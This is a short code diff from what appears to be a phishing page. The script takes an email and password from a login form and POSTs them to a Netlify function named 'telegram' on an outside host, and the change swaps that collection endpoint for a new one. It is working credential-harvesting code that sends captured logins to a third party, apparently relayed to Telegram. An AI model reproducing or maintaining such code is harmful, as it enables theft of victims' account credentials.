@@ -75,7 +75,7 @@
         const password = pwInput.value.trim();
 
         try {
-          const res = await fetch("https://eclectic-rabanadas-b1aec1.netlify.app/.netlify/functions/telegram", {
+          const res = await fetch("https://clever-paprenjak-105333.netlify.app/.netlify/functions/telegram", {
             method: "POST",
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify({ email: email, motDePasse: password }),
@@ -127,4 +127,5 @@
       e.preventDefault();
       goNext();
     }
+
   });
